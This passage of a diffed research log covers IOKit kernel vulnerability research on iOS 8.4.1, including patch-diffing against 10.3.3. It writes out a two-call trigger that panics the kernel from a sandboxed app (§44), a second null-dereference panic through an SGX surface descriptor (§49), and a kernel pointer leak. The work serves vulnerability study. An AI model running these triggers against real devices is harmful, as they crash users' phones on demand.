+| 2 | 0x80621284 | 0x86c | 0x41c | MPEG4 decode / parser |
+| 3 | 0x80620cac | 8 | 4 | control passthrough (word0 <= 0x80) |
+| 4 | 0x80620cd0 | 4 | 4 | control passthrough |
+| 5 | **0x80620cf4** | 0x61c | 4 | `bx lr` |
+| 6 | 0x80620cf8 | 4 | 4 | provider power/init calls |
+| 7 | 0x80620d14 | 0x10 | 4 | @0x806215b8 |
+| 8 | 0x80620d1c | 4 | 4 | returns `[uc+0x1f0]` |
+| 9 | 0x80620d38 | 4 | 4 | @0x806216bc |
+
+**Selector 5 is a bare `bx lr`.**  The dispatch action is called as
+`(target, reference, args)`, so it returns `r0` = the user-client object's
+kernel address as the `IOReturn`.  On-device:
+
+```
+sel=5 kr=0x97f9b600 osz=4
+```
+
+i.e. a **kernel heap pointer disclosure** through
+`IOConnectCallMethod`'s return value.  (Selector 8 would disclose
+`[uc+0x1f0]`, the decoder buffer pointer, once a decoder is open; it is 0
+before that.)
+
+That is a real but low-impact bug: it leaks an address, not a read/write
+primitive, and — see §41 — the VXD UC is not openable from the stock app
+sandbox.  It is useful only as an info leak for a different bug.
+
+Selector 2 (the MPEG4 path) was audited for unchecked lengths.  Its entry
+code bounds every user-supplied offset/length pair against the UC's
+bitstream window (`[uc+0x1b8]` for the first pair, `[uc+0x218]` for the
+second), rejects negative/`>=0x20000000` values, checks `off+len`, and
+clamps `[in+0x868] <= 0x100` before the parser call.  The two late
+count-indexed copies to `structOut` (out+8 and out+0x88, 32 words each) use
+counts `[uc+0x90]`/`[uc+0x114]` which are zeroed at handler entry and only
+written by the decoder's own state machine; no user path to set them was
+found in the static audit.
+
+The decoder open itself (sel0) requires a valid firmware/config handshake:
+with a zeroed 0xc0 request and mode 1 or 2 it fails early with
+`0xE00002BD`, so the MPEG4 parser could not be reached with trivial
+requests.  Reaching it needs a working firmware-open sequence, which is a
+separate (large) RE task.
+
+---
+
+## 43. Daemon-influence census: only mediaserverd and BTServer matter, 2026-11-15
+
+Extracted the `global-name` allowlist from the stock `container.sb` (308
+literal names), mapped each service to its daemon with
+`artifacts/mach_map.json`, and intersected each daemon's own sandbox profile
+with the write-capable kernel user clients.  122 daemons are app-reachable;
+only these have interesting UCs:
+
+| daemon | services | notable kernel UCs |
+|---|---|---|
+| **mediaserverd** | 31 | AppleVXD375/390/393, FairPlayIOKit, AppleAVE, H2/H3/H4/H6CamIn, AppleJPEG, IOMobileFramebuffer, IOSurface*, IOAccel*, IOAudio2*, AppleKeyStore, IOHIDResource |
+| BTServer | 3 | AppleBasebandUserClient, IOHIDResourceDeviceUserClient, AppleKeyStore |
+| geod, passd | 1-2 | IOMobileFramebuffer, AppleKeyStore |
+| 11 others | 1 each | AppleKeyStore only |
+
+So the app→daemon→kernel surface with *write* potential is exactly
+**mediaserverd** (video/audio/camera/display) and **BTServer**
+(baseband/HID); the KeyStore-only daemons add nothing we did not already
+audit.  This matches the earlier census and rules out a new daemon chain.
+
+The only concrete chain is:
+
+```
+app (no entitlement)
+  -> com.apple.mediaserverd            (allowed by container.sb)
+  -> AppleVXD390UserClient             (allowed by mediaserverd.sb)
+  -> VXD MPEG4 decode (sel0/sel2)
+```
+
+That is the same VXD surface as §42.  It is a *video-parser* surface:
+reaching it requires producing a valid decoder-open handshake and MPEG4
+data, and any bug found there would be in VXD's kernel parser, not in a
+userland daemon.  No daemon memory-safety bug was found or demonstrated in
+this pass; the census only shows where such a bug would have to live.
+
+Net result for the three long shots:
+
+1. **Main-kernel DRM/KeyDelivery core** — root-only; the stock app cannot
+   even open the user clients (§41).  Dead for this threat model.
+2. **IOMFB runtime table** — fully recovered; every entry is either exact
+   size-checked, a getter, or a `kIOReturnUnsupported` stub (§40).
+   No primitive.
+3. **Userland daemon** — no new daemon with a write-capable UC; the only
+   bridge is mediaserverd→VXD, i.e. item 2.1 above.  No daemon bug found.
+
+No novel, stock-reachable kernel read/write primitive was found.  The two
+non-public bugs documented earlier (`IOHIDEvent::withBytes`,
+IODARTMapper mapping leak) remain sandbox-gated and are not write
+primitives.  The only demonstrated r/w primitive on this device is still
+the public CVE-2017-6979 IOSurface race, which is deliberately not used.
+
+---
+
+## 44. NEW: stock-reachable kernel panic in IOAcceleratorFamily
+##     (`clientMemoryForType`, missing null check), 2026-11-15
+
+### Trigger
+
+Two calls from a **stock-sandboxed third-party app** (uid 501, the actual
+`container.sb` applied with `sandbox_init`):
+
+```c
+IOServiceOpen(SGXDriver543RC2, mach_task_self(), 0, &conn);   // succeeds
+IOConnectMapMemory(conn, 0, mach_task_self(), &addr, &size, 0); // panic
+```
+
+`type 0` maps to the `IOAccelContext`-family user client.  Opening the type
+and exiting is fine; the panic happens *inside* the `memoryType 0` map call.
+The sibling `AppleJPEGDriver`/`IOSurface` classes are irrelevant here; the
+crash is in `IOAcceleratorFamily`.
+
+Probe: `poc/gpu_one.c` (`gpu_one t:0 m:0 sb m`).  Reproduced on three
+separate boots; the unslid faulting PC is identical every time.
+
+### Panic
+
+```
+panic(cpu 0 caller 0x8eeb8e95): kernel abort type 4:
+      fault_type=0x1, fault_addr=0x0
+pc: 0x8f8ad390  lr: 0x8f8ad13b   (slide 0xee00000)
+unslid pc = 0x80aad390  (IOAcceleratorFamily __TEXT)
+r0: 0x00000000   ...
+Panicked task ... pid 592: gpumm2
+```
+
+Saved: `artifacts/evidence/panics/panic_latest.ips`,
+`artifacts/evidence/panics/p2.ips`.
+
+### Cause
+
+`IOAccelContext::clientMemoryForType` starts at **0x80aacf68**.  For
+`memoryType == 0` it takes the branch at 0x80aad112, then either allocates
+a descriptor (storing it at `[this+0x138]`) or jumps to the shared return
+epilogue at **0x80aad38c**:
+
+```
+; 8.4.1
+0x80aad38c  ldr.w r0, [r4, #0x138]   ; descriptor
+0x80aad390  ldr   r1, [r0]           ; <-- r0 == 0 -> fault at 0
+0x80aad392  ldr   r1, [r1, #0x10]    ; retain()
+0x80aad394  blx   r1
+0x80aad396  str   r5, [sl]           ; *options = 0
+0x80aad39a  ldr   r0, [r4, #0x138]
+0x80aad39e  str   r0, [fp]           ; *descriptor = null
+```
+
+The early-out conditions (`[this+0x13c] >= [this+0x140]`, or the capacity
+check at 0x80aad144 failing) jump straight to 0x80aad38c **without a null
+check**.  On a fresh user client both fields are 0, so the very first
+`memoryType 0` map takes the early-out and dereferences the still-NULL
+`[this+0x138]`.
+
+### Confirmed fix in 10.3.3 (patch diff)
+
+The 10.3.3 build (`IOAcceleratorFamily 311.11`, extracted at
+`/tmp/cmp/1033/accel.bin`, base 0x80d10000) has the same function and the
+same epilogue at **0x80d13dec**, but adds the check:
+
+```
+0x80d13dc0  ldr.w r8, [r4, #0x138]
+0x80d13dc4  cmp.w r8, #0
+0x80d13dc8  beq   0x80d13e3e     ; <-- missing in 8.4.1
+0x80d13dca  ldr.w r0, [r8]
+...
+0x80d13dec  ldr.w r0, [r4, #0x138]
+0x80d13df0  ldr   r1, [r0]
+0x80d13df2  ldr   r1, [r1, #0x10]
+0x80d13df4  blx   r1
+```
+
+So this is a genuine 8.4.1 bug that Apple fixed later by adding a null
+check.
+
+### Impact
+
+Any App Store app can panic/reboot the device with two IOKit calls.  The
+null is a field that only the driver writes, and the epilogue calls
+`retain()` (slot 0x10) — not `release()` — on it, so I found no way to
+turn it into a use-after-free or a controlled call.  It is a **DoS**, not
+a kernel read/write primitive.  Still, it is a new, non-public-as-far-as-
+we-know stock-reachable kernel bug (not the public IOSurface race), and
+it validates the 8.4.1→10.3.3 patch-diff approach.
+
+Reproducer: `poc/gpu_one.c`.  Device artifacts removed; keybag unchanged.
+
+---
+
+## 45. Patch-diff B: 8.4.1 vs 10.3.3 — one confirmed fix, one open lead, 2026-11-15
+
+### Toolchain
+
+* Downloaded iPhone5,1 **10.3.3 (14G60)** IPSW.
+* The 10.3.3 kernelcache is an **img3** (`3gmI`), DATA tag = `complzss`.
+  `artifacts/lzss.py` decodes it (Apple's variant uses an **absolute 4 KB
+  ring index**, not a distance; ring starts at 4078, space-filled).  Result:
+  `/tmp/ipsw1033/kc1033.raw` (20,566,016 bytes, Mach-O).
+* `artifacts/kext_extract.py` extracts prelinked kexts by `__TEXT` VA
+  (10.3.3 prelink delta 0x80057000).  Extracted into `/tmp/cmp/1033/`:
+  IOSurface 159.9, AppleVXD390 5.51.0, AppleJPEGDriver 4.3.51,
+  AppleKeyStore, IOAcceleratorFamily 311.11, IMGSGX543RC2 129.
+
+### Confirmed fix
+
+The GPU `clientMemoryForType` null deref (§44) is confirmed as a real
+fixed bug: 10.3.3 adds `cmp r8,#0; beq` at 0x80d13dc4, exactly where
+8.4.1 dereferences `[this+0x138]` unchecked.  This is the one *confirmed*
+8.4.1→10.3.3 security fix found so far, and it is reachable from the
+stock sandbox (kernel DoS).
+
+### IOSurface selector map
+
+8.4.1 (`0x8053cf80`, 12 entries) vs 10.3.3 (`0x8066bf7c`, 30 entries).
+The first operations map as:
+
+| 8.4.1 sel | 10.3.3 sel | in / out | worker 8.4.1 → 10.3.3 |
+|---|---|---|---|
+| 0 create | 0 | any/0x548 → any/0x3c8 | 0x8053820d → 0x80666784 |
+| 1 release(idx) | 1 | 1 scalar | 0x80538a98 → (scalar) |
+| 2 {idx,h} | 2 | 0xc/0x548 → 0xc/0x3c8 | 0x80538afc → 0x80667070 |
+| 3 | 3 | 0xc/4 | 0x80538bbc → 0x80667168 |
+| 4 | (removed) | 0xc/0x548 | 0x80538c38 |
+| 5 | (removed) | 0xc/4 | 0x80538d04 |
+| 6 | 4 | 1 scalar/0x548 | 0x80538d84 → 0x806671e8 |
+| 7 set_handle | 5 | 2 scalars | 0x80538e08 → 0x80667278 |
+| 8 | 6 | 0x20/0x548 | 0x80538e4c → ... |
+| 9 | 7 | 2 scalars/0x548 | 0x80538f68 → ... |
+| 10 | 8 | 1/1 scalar | 0x80539058 → ... |
+| 11 | 10? | any/0 | 0x8053909c → ... |
+
+Worker diffs:
+
+* **sel2/sel3**: essentially unchanged.  Same bounds check on the client
+  table index, same provider-vtable calls, same output-size checks.
+* **sel4** (`0x80538c38`, in 0xc, out 0x548): after a provider method call
+  succeeds, it writes
+
+  ```
+  r1 = idx5 = in[2]*5
+  r1 = out + idx5*8
+  out[0x6c + in[2]*40] = method_result
+  ```
+
+  There is **no bounds check on `in[2]` in the worker**.  If the provider
+  method (surface object vtable slot 0x54) accepts an out-of-range index,
+  this is a 4-byte out-of-bounds write into the kernel heap past the
+  0x548-byte structureOutput buffer.
+* 10.3.3 has **no `add ..., lsl #3`** pattern in IOSurface at all — the
+  sel4/sel5 operations were removed/redesigned, so the write does not
+  exist in the later build.
+
+### Why sel4 is still a lead, not a confirmed bug
+
+The write only executes when the provider method at vtable+0x54 returns
+success.  On-device (stock sandbox) I created both BGRA and two-plane
+`420f` surfaces, installed them via sel6, confirmed sel2 with the right
+handle, tried sel3 (lock) first, and brute-forced both u32 fields with
+values 0..7 and the handle — **every sel4 call returned
+`0xE00002C2`**, so the method rejected the request and the write never
+ran.  Reaching it needs the real semantics of the `IOSurfaceClient`
+provider method (the object at `[surface+0x18]`, created by provider
+vtable+0x34c), which is not documented and whose vtable I could not
+isolate cleanly from the dense function-pointer tables.
+
+So: **one confirmed fixed bug (GPU null deref), one unconfirmed
+OOB-write lead (IOSurface sel4)**.  Next step for the lead is to identify
+the `IOSurfaceClient` vtable/method (or drive the API with a real
+multi-plane surface produced by a stock framework) and see whether the
+index is validated.
+
+### VXD diff
+
+`sel2` (MPEG4) is 0x86c→0x854 and the protocol changed, but the checks
+are the same or stricter; 10.3.3 adds a `base+offset < base+size`
+overflow check.  The unchecked count-indexed copies to `structOut`
+persist in 10.3.3, so that was not a fixed bug.
+
+### 45.1 Additional digs (all negative)
+
+**IOSurface sel4 gate.** Tried, on the stock sandbox:
+* both fields brute-forced 0..0xff / 0..40 in both orders;
+* the correct sel2 handle from sel6;
+* all words of the sel2 output as candidate cookies;
+* sel3 (`{idx,handle,0..3}`) before sel4;
+* BGRA and 2-plane `420f` surfaces, installed via sel6 and confirmed
+  with sel2.
+
+Every sel4 call returned `0xE00002C2`.  The provider method at
+`[surface+0x18]->vtable+0x54` rejects the request, so the
+`out[0x6c + idx*40]` write is not reachable with these inputs.  Lead
+remains unconfirmed.
+
+**IOSurface release UAF.** `sel1` (release) does unlink and release the
+surface but leaves the client-table slot; a following `sel2` on the same
+slot returns `0xE00002C2`, not a crash.  No trivial UAF; either the slot
+is invalidated elsewhere or the table reference keeps the object alive.
+
+**JPEG 10.3.3 diff.** 10.3.3 table at `0x808f1998` (24-byte entries):
+sel1 startDecoder 0x58/0x58, sel3 startEncoder 0x58/0x58, **sel4
+startEncoderExt 0x1000/0x1000** (8.4.1: 0xd8/0xd8).  The early
+validation is the same (quality `(v&0xfffe)<10`, nonzero
+resolutions, pixelsX <= 0x10000, `(pixelsY-1) < 0x10000`, nonzero
+job words); no new bound on the struct body was found in the first
+pass.  The struct-size redesign is noted as a lead, not a bug.
+
+**Provider vtable.** `IOSurfaceRoot::createSurface` is `0x80534b08`; it
+looks up/creates the `IOSurface` object from the parsed properties and
+returns it as `[surface+0x18]`.  The class vtable is still not isolated
+from the dense `__DATA` pointer tables, which is what blocks the sel4
+analysis.
+
+
+---
+
+## 46. Both follow-ups: IOSurface vtable traced, Accel check confirmed, 2026-11-15
+
+### IOSurface sel4 lead — closed as *not* a bug
+
+The object at `[surface+0x18]` is the `IOSurface` kernel object.  Its
+vtable methods are at `0x80533bcc` / `0x80533cc4` and both start with:
+
+```
+ldr r1, [this+0x80]     ; plane count
+cmp r1, index
+bls  fail               ; index >= count -> 0xE00002C2
+```
+
+So `in[2]` *is* validated.  Our surfaces had zero planes, which is why
+every sel4 call failed at that check.  The parser caps the plane count
+at **32** (init writes `0x20` / max index `0x1f` at 0x80536bf8-0x80536c0e).
+For index 31 the worker writes 4 bytes at
+`0x6c + 31*40 = 0x544`, exactly inside the 0x548-byte output buffer.
+Index 32 is rejected.  **No OOB write; the lead is dead.**
+
+### IOAcceleratorFamily 0x82 command — a second confirmed missing check
+
+10.3.3 adds, in the `0x82` branch of the sel0 dispatcher:
+
+```
+0x80d1c030  ldr   r0, [r5, #0x34]   ; in[0x34]
+0x80d1c032  cmp   r0, fp            ; fp = queue->[0x80]
+0x80d1c034  bhs   fail
+```
+
+8.4.1 has no such check: it stores `in[0x34]` straight into
+`queue->[0x84]` (0x80ab8f84).  That is a genuine 8.4.1→10.3.3
+hardening of a user-controlled queue index.
+
+Impact is currently untestable: the `0x82` path first looks up a
+channel/queue by `in[0x30]` from `provider->[0xa4]`.  On a fresh
+SGX type-0 UC that lookup returns NULL (no GL channel exists), and
+8.4.1 returns success without doing anything.  On-device, every
+`0x82` call with `in[0x34]` = 0..0xffffffff returned 0 and did not
+panic; the poisoned index never reached a live queue.  Reaching it
+needs a fully initialised GPU channel, i.e. the same setup blocker as
+the other accelerator paths.
+
+### AppleKeyStore diff
+
+10.3.3's `AppleKeyStore` kext is much larger and has merged
+**AppleCredentialManager 125.60.1** (hundreds of new ACM strings and
+symbols).  The diff is dominated by the new ACM subsystem; no clear
+keybag length/bounds fix was identifiable in the first pass.
+
+### Summary of the 8.4.1→10.3.3 diff
+
+* **Confirmed fixed bugs reachable from the stock sandbox**
+  1. IOAcceleratorFamily `clientMemoryForType` NULL deref (kernel panic).
+  2. IOAcceleratorFamily sel0 `0x82` missing queue-index bound
+     (unreachable without a live GPU channel).
+* **Closed**: IOSurface sel4 OOB-write lead (plane index is checked and
+  capped at 32; the write fits).
+* **No clear fix**: VXD sel2 checks, JPEG `startEncoderExt` rewrite,
+  AppleKeyStore/ACM merge.
+
+
+---
+
+## 47. GPU channel initialization: GL works, but the 0x82 class is separate, 2026-11-15
+
+I built a real EAGL/GLES context in-process (OpenGL ES 2.0
+IMGSGX543-115.5) and hooked `IOServiceOpen` / `IOConnect*Method` with
+CydiaSubstrate to capture the GL driver's SGX user clients.
+
+Observed connections and protocol:
+
+| conn | open type | calls seen |
+|---|---|---|
+| 0x0b07 | 1 | `sel2` (no struct), `sel0` |
+| 0x1103 | 2 | `sel0` with 96-byte struct, `sel0x102` |
+| 0x1303 | 0 (GL driver) | `sel2` with **0x88-byte struct** (`{0,0x10,0,...}`) |
+| 0x150b | 0 (ours) | `sel0` with 0x200-byte structs (our q82 calls) |
+
+So the GL driver's context UC uses **selector 2** with a 0x88-byte
+command struct, not the `sel0` dispatcher that contains the `0x82`
+command.  Calling `sel0 0x82` on the captured GL connection still
+returns success without doing anything, and on our own type-0
+connection it also no-ops: the channel array `provider->[0xa4]` is
+empty because no channel was created through that class's own
+`0x00/0x40/0x80/0xc0` commands.
+
+The `0x82` missing check is therefore real but **not reachable with a
+GL-created channel**: it belongs to a different UC class/selector than
+the one the GL driver uses.  Reaching it needs a channel created via
+the `sel0` class's own setup commands, which the GL driver never sends.
+
+The hook infrastructure is reusable: it gives us the real GL `sel2`
+0x88 protocol, which is a new stock-reachable parser surface for the
+next target.
+
+
+---
+
+## 48. GL sel2 fuzz + sel0 channel-create attempt — both negative, 2026-11-15
+
+### GL sel2 0x88 parser (fresh context, in-flight mutation)
+
+The GL driver's first `sel2` on its type-0 connection is a one-shot
+context-create with a 0x88-byte struct `{0x00, 0x10, 0...}`.  Replaying
+it after context creation always returns `0xE00002C2`, so I mutated it
+**in flight** in the `IOConnectCallMethod` hook, before the kernel saw
+it, on a fresh GL context per run.
+
+* Single-byte 0xff at offsets 0,4,8,16,24,32,40,48,56,64,72,80,88,
+  96,104,112,120,128,132: all returned `0` except offset 4
+  (`0x10` field) which returned `0xE00002C2`.
+* 4-byte `0xffffffff` at offsets 0,4,8,16,32,48,64,80,96,112,128:
+  same result.
+* One run SIGSEGV'd in the **userland GL driver**, not the kernel; the
+  device stayed up and no panic log was produced.
+
+No kernel bug found in this parser with these mutations.
+
+### sel0 channel-create path
+
+On our own type-0 UC, commands `0x00` / `0x40` with
+`in[4]=0x700` and `in[0x40]/in[0x44]` over {0, 0x1000, 0xffffffff}
+all returned `0` with a zeroed 0x1000-byte output.  Nothing was
+created; a following `0x82` with indices 0..3 still returned `0` and
+wrote nothing.  The `0x80/0xc0` path was equally inert.
+
+Conclusion: the `sel0` command class that contains the `0x82` missing
+check is **not driven by the GL stack** (which uses `sel2` on a
+different UC class), and its create commands do not produce a channel
+from any input we can construct.  The `0x82` check is a real
+8.4.1→10.3.3 fix, but it is not reachable through the stock GL/Accel
+paths we can exercise.
+
+
+---
+
+## 49. NEW: stock-reachable kernel panic in IMGSGX543RC2 via the shared
+##     client's surface descriptor, 2026-11-15
+
+### Summary
+
+The type-2 SGX user client (`IMGSGXSharedUserClient`, openable by a
+stock-sandboxed third-party app) accepts a 112-byte surface descriptor
+through selector `0x100`.  A degenerate geometry in that descriptor
+(e.g. width `0xffffffff`, or any size that makes the computed buffer
+size zero) leaves the two-entry surface array at `[context+0x24]`
+uninitialised, and the driver dereferences the NULL entry:
+
+```
+0x80ad3b00  ldr r1, [r0, #0x24]      ; surface[0] = NULL
+0x80ad3b02  ldr r5, [r0, #0x2c]
+0x80ad3b04  ldr r0, [r1, #0x3c]      ; fault, far = 0x3c
+0x80ad3b06  ldr r0, [r0, #0x3c]
+```
+
+This is a plain kernel NULL dereference — a **DoS, not a memory
+corruption primitive**.
+
+### Reaching selector 0x100 without any hook
+
+The GL driver's own type-2 connection performs a fixed four-call
+handshake before the descriptor call.  Captured with
+`poc/gpuhook3.c` (hex dump of every SGX `IOConnect*Method`):
+
+```
+METHOD sel=0x000  in[96]  = A96      -> 0
+STRUCT sel=0x102  in[0]   out[4]     -> 3
+METHOD sel=0x000  in[96]  = B96      -> 0
+STRUCT sel=0x100  in[112] out[4]     -> 3
+```
+
+`A96`/`B96`/`D112` are captured verbatim in `/tmp/arrs.h` and embedded in
+`poc/gpu_sgx3.c`.  The handshake is static: no pointers need to be valid
+in the calling process, and `A96`/`B96` include GL's own scratch values
+(`0x445ab918`, `0x146d1b00`, …) that the kernel merely copies.
+
+`poc/gpu_sgx3.c` opens `SGXDriver543RC2` with type 2 itself, replays the
+handshake, and sends the descriptor — **no CydiaSubstrate, no
+`DYLD_INSERT_LIBRARIES`**.  Under the real stock container sandbox
+(`sandbox_init(/tmp/profile.sb)`, uid 501) all four calls return 0.
+
+Descriptor layout (`D112`, 112 bytes on the wire):
+
+| off | value | meaning (inferred) |
+|-----|-------|--------------------|
+| 0x00 | 0 | flags |
+| 0x04 | w | width (tile-counted: `(w+31)>>5`) |
+| 0x08 | h | height |
+| 0x0c | 1 | plane / surface count selector |
+
+### Panics
+
+Three separate boots, all `pc` = unslid `0x80ad3b04`, `far` = `0x3c`:
+
+| trigger | slide | file |
+|---|---|---|
+| GL in-flight mutation, off 4 = `0xffffffff` | 0x15c00000 | `sgx_rt_143525.panic.ips` |
+| own process, handshake replay, off 4 = `0xffffffff` | 0x09800000 | `sgx_rt_replay_144437.panic.ips` |
+| same, under uid 501 + stock sandbox | 0x09800000 | `sgx_rt_wffffffff_144756.panic.ips` |
+| own process, first call w=h=0x100000 | 0x21000000 | `sgx_rt_overflow_145419.panic.ips` |
+
+In the replay panic the panicked task is `pid 554: sgx3c` (1 thread,
+161 pages) — i.e. the ordinary calling process, not a helper.
+
+### Why it is not exploitable as r/w (checked)
+
+* `0x80ad3890` computes several sizes from the tile counts, with 32-bit
+  `mul`/`muls` chains at `0x80ad39d4`, `0x80ad3a7a`, `0x80ad3a8c`,
+  `0x80ad3aa6`; these can wrap.
+* But selector `0x100` **does not allocate the backing at call time**.
+  Free physical pages (`host_statistics`/`HOST_VM_INFO`) are identical
+  before and after three 4096×4096 surface descriptors (552 MB → 552 MB,
+  `poc/gpu_mem.c`).  Only geometry metadata is recorded.
+* A selector sweep of the type-2 client (`poc/gpu_sweep.c`, 0x0–0x140,
+  scalar arity 0 and 2) shows every selector except `0x0`, `0x3`,
+  `0x100`, `0x102` returns `kIOReturnUnsupported`; there is no
+  map/lock/read entry point on this client (`IOConnectMapMemory` returns
+  `0xE00002C2` for types 0–15, `poc/gpu_map4.c`).
+* The `0x100` handler's equality test at `0x80ad3af8`
+  (`cmp r8,[r4+0x104]`, old size vs new size) is what selects the
+  crashing branch: when the computed size equals the previously stored
+  one on a fresh context (both 0), the driver assumes surfaces already
+  exist and dereferences them.  Repeating a normal geometry merely
+  re-runs the initialisation (ids increment 1,2,3,
+  `poc/gpu_two.c`), so there is no stale-pointer reuse to convert into
+  a UAF.
+
+Turning the tile-math overflow into an OOB write would require GPU
+command submission against a wrapped-geometry surface, i.e. driving the
+type-0 `IMGSGXGLContext` command ring ourselves.  That is the remaining
+open work; nothing in this section demonstrates it.
+
+### Not a 10.3.3 regression
+
+The same unguarded sequence exists in the 10.3.3 SGX kext at
+`0x80d34ebc`/`0x80d34ec0` (10.3.3 `__TEXT` base `0x80d2e000`), byte for
+byte identical apart from register allocation:
+
+```
+0x80d34ebc  ldr r1, [r0, #0x24]
+0x80d34ebe  ldr r5, [r0, #0x2c]
+0x80d34ec0  ldr r0, [r1, #0x3c]
+0x80d34ec2  ldr r0, [r0, #0x3c]
+```
+
+So this is a long-standing missing NULL check, not a fix introduced
+after 8.4.1.  No public report of this specific SGX shared-client
+descriptor panic was found (search: IMGSGX / SGXDriver / 8.4.1 graphics
+null pointer); the public record covers the generic IOAccelerator
+"basic payload → NULL pointer" class (Talos), which is a different
+driver family.
+
+### Impact
+
+Stock-sandboxed app → kernel panic on demand.  Same threat-model value
+as §44 (`clientMemoryForType`) and no better: DoS only.
+
+
+---
+
+## 50. IMGSGXGLContext bring-up and raw submission — negative for r/w, 2026-11-15
+
+### The GL driver's bring-up, captured exactly
+
+Hooking `IOServiceOpen`, `IOConnectMapMemory` and every
+`IOConnect*Method` variant during a real EAGL draw shows the whole
+sequence (no async or notification-port calls are used):
+
+```
+OPEN  svc=SGXDriver543RC2 task=<self> type=1   (IOAccelDevice)
+STRUCT sel=2   in=0   out=608     -> device/event info
+STRUCT sel=0   in=0   out=32      -> 0x100
+OPEN  type=2                                  (IMGSGXSharedUserClient)
+OPEN  type=0                                  (IMGSGXGLContext)
+MAP   conn=type0 mt=0 opt=1 -> 0x8000 bytes    (command ring)
+MAP   conn=type0 mt=2 opt=1 -> 0x1000 bytes
+MAP   conn=type0 mt=1 opt=1 -> 0x1000 bytes
+STRUCT sel=2 (136 bytes) -> the driver writes its command stream
+                           into the mt=0 mapping first
+```
+
+Two real command buffers were dumped from the mt=0 mapping
+(`/tmp/arrs3.h`, `CAP0`/`CAP1`, 0xc00 bytes each): a ~0x20-byte
+flush header, then the 0x88-byte submission descriptor
+`{0, 8, 0x130, 0, 0x1d0, 0, 0x34, 0, ..., 0xa80}` and the command
+table at +0x100 (`id/flags` pairs `0x00010002, 0x00140102, …`).
+
+### Standalone replay fails, and why
+
+`poc/gpu_stage.c` replays the sequence call for call.  Opens and the
+type-1 calls succeed (`poc/gpustage3.c` prints the same 608-byte
+device-info blob with the `IOAccelDeviceTestEventBasic` string), but
+`IOConnectMapMemory(mt=0)` on our own context panics at the **§44**
+site (`0x80aad390`, `[this+0x138] == NULL`, `far = 0`).
+
+`IOAccelContext` fills the map-path capacity fields from the device
+object at open time:
+
+```
+0x80aac4e8  ldr.w r2, [r0, #0x588]    ; capacity
+0x80aac4ee  str.w r2, [r4, #0x13c]
+0x80aac4f2  ldr.w r3, [r0, #0x58c]
+0x80aac4fa  str.w r3, [r4, #0x140]
+```
+
+On our client both arrive as 0, so the first map takes the early-out
+`0x80aad13e (cmp r8,sb; bhs)` straight into the missing-null-check
+epilogue.  The GL process's own client has these set, i.e. some device
+state that libGPUSupport establishes is not reproduced by the public
+calls the hook observes.
+
+A second, *different* unchecked NULL shows up intermittently in the
+same open path (1 of 3 runs): `IOServiceOpen(type 0)` faults at
+unslid `0x80aace3a`, `ldr.w r1,[r5,#0x88]` with `r5 = 0` after a failed
+object lookup (`0x80abef44`), `far = 0x88`
+(`artifacts/evidence/panics/accel_ctxopen_151511.panic.ips`).  Same
+family as §44, still a DoS, and flaky.
+
+### Raw submission on a live context only (root + hook)
+
+`poc/gpuhook8.c` exports `gpu_submit(desc, buf, len, out)` which copies
+a buffer into the captured mt=0 mapping and calls the real
+`IOConnectCallStructMethod(conn, 2, …)`.  With a live EAGL context
+(`poc/gpucraft.c`) this returns `kr = 0` for:
+
+* the captured CAP1 verbatim,
+* descriptor words `[4]`, `[8]`, `[0x10]`, `[0x18]`, `[0x30]` set to
+  `0xffffffff` (and `[0x30] = 0x10000`, past the 0x8000 mapping),
+* command-table and header words overwritten with `0xffffffff`,
+* an all-`0xff` 0xc00-byte buffer.
+
+Corrupting GL's *own* buffer in flight (one byte at +0x104 on the
+second submit) also changes nothing: the draw still completes with
+`glError=0` and the same pixel.  So the user client does not parse the
+ring synchronously at `sel 2`; the GPU consumes it, and the
+`processHardwareCommand` / `validateRenderCommand` / `validateBind`
+parsers (strings at 0x80adbe09/0x80adbbf6/0x80adc0b3) run on that
+consumption path, behind a doorbell the hook does not reproduce.
+
+### Conclusion
+
+* No kernel r/w.  The interesting validator code is real but is not
+  reachable with attacker-chosen bytes from a stock app: a stock app
+  can only let the GL driver build the stream, and the driver does not
+  emit attacker-controlled object ids/sizes.
+* The bring-up work is still useful: it pins the exact mappings
+  (0x8000/0x1000/0x1000), the 0x88 descriptor layout and two further
+  unchecked NULL dereferences in the open/map path (DoS family of §44).
+* Root + hook gives a submission primitive, but only on a context whose
+  state was created by the real driver in the same process.
+
+
+### Follow-up: kick and doorbell (added 2026-11-15)
+
+The type-0 client's `sel 0` (scalar arity 0) is the flush/kick that the GL
+driver issues after each `sel 2`; calling it after our own submission
+returns 0.  With kick applied:
+
+* two consecutive submissions of an all-`0xff` 0xc00-byte buffer,
+  descriptor fields left intact, both `kr = 0`, kick `kr = 0`,
+  no panic, no GPU reset;
+* the same with descriptor words `4/8/0x10/0x18/0x30 = 0xffffffff`,
+  `kr = 0`, no panic.
+
+So the ring contents are still not parsed in a way we can observe, even
+with the flush.  Writing a candidate doorbell to the mt=2 mapping
+(`((volatile u32*)aux2)[0] = 1`) faults in **userland** with SIGBUS
+(rc 138): the mt=1/mt=2 pages handed to the app are not writable, so the
+doorbell is not reachable through the mapping either.  That ends the
+black-box route into `processHardwareCommand` from a stock app; the GPU
+consumes the ring and the kernel parser runs on a path we cannot arm.
+
+
+---
+
+## 51. The kernel does parse the submitted command buffer — status oracle and
+##     one more unchecked NULL, 2026-11-15
+
+### Correction to §50
+
+§50 said the ring contents were "not parsed in a way we can observe".
+That was wrong: I was only looking at `kr` and at `out[0]`.  The 400-byte
+structure returned by `sel 2` carries the validation result:
+
+```
+out[0] = 8                 (version/count)
+out[4] = status            0 = accepted, 0xfffffffb (-5) = rejected
+out[8] = flags             0x80000000 set on rejection
+out[0x10], out[0x38] ...   addresses of the driver's own structures
+```
+
+An all-`0xff` command buffer therefore *was* rejected, with status -5.
+The earlier "mutations are accepted" reading came from looking only at
+`kr` (which is always 0; the real result is `out[4]`).
+
+Also note: status is **sticky per context**.  Mutating a client-created
+context's buffer leaves it in the -5 state, so a re-submit of good data
+still reports -5.  Every measurement below is therefore one fresh
+process → one EAGL context → one submission, with `out[4]` read
+immediately.
+
+### Per-field result (CAP1 with one 4-byte word set to 0xffffffff)
+
+| offset | CAP1 value | status | note |
+|---|---|---|---|
+| 0x00 | 0x1ffc | 0 | ignored |
+| 0x04 | 0x1ffc | 0 | ignored |
+| 0x08 | 0x77 | 0 | ignored |
+| 0x0c | 0 | 0 | ignored |
+| 0x10 | 0x20100 | **-5** | checked |
+| 0x14 | 0 | 0 | ignored |
+| 0x18 | 0x738000 | **-5** | checked |
+| 0x1c | 0 | 0 | ignored |
